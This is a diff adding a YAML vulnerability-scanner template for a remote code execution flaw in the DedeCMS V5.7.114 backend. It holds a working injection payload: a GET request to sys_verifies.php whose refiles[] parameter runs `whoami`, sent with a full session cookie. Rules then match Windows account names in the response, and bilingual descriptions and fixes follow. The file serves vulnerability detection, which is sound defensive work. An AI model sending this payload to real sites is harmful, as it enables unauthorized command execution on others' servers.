@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0010
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /dede/sys_verifies.php?action=getfiles&refiles[]=123${${print%20`whoami`}}
+    Headers: 'Cookie: menuitems=1_1%2C2_1%2C3_1%2C4_1%2C5_1%2C6_1; PHPSESSID=89s6bbv2d1unokav5grt4bk2g4; DedeUserID=1; DedeUserID1BH21ANI1AGD297L1FF21LN02BGE1DNG=10acd9938ef3615d; DedeLoginTime=1720327720; DedeLoginTime1BH21ANI1AGD297L1FF21LN02BGE1DNG=c5e6c12f26661f56; _csrf_name_236f0c58=6d608f0ee0d0e0b59410565dfeec6b2b; _csrf_name_236f0c581BH21ANI1AGD297L1FF21LN02BGE1DNG=bc5881b7b91f1bd9'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - dedecms
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: DedeCMSV5.7.114后台sys_verizes.php存在远程代码执行漏洞
+    Description: |-
+      DedeCMS V5.7.114存在远程代码执行漏洞。产生该漏洞的原因是，虽然sys_verizes.php对编辑的文件进行了一定的限制，但攻击者仍然可以绕过这些限制并以某种方式编写代码，从而允许经过身份验证的攻击者利用该漏洞执行任意命令并获得系统权限。
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="DedeCMS网站内容管理系统"
+  en:
+    Name: DedeCMS V5.7.114 Backend sys_verizes.php Remote Code Execution Vulnerability
+    Description: |-
+      DedeCMS V5.7.114 has a remote code execution vulnerability. The cause of this vulnerability is that although sys_verizes.php imposes certain restrictions on the files being edited, an attacker can still bypass these restrictions and write code in a certain way, allowing an authenticated attacker to exploit the vulnerability to execute arbitrary commands and gain system privileges.
+      The response body contains the output of `whoami` (a Windows account name) — the command execution result is echoed back, which is hard evidence.
+      The echo signature is short; a false positive may occur if the page itself contains the same text (please manually review the matched evidence); targets without echo should use out-of-bound (oob) templates instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); use argument-array style calls and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="DedeCMS网站内容管理系统"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407191227658.png)
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
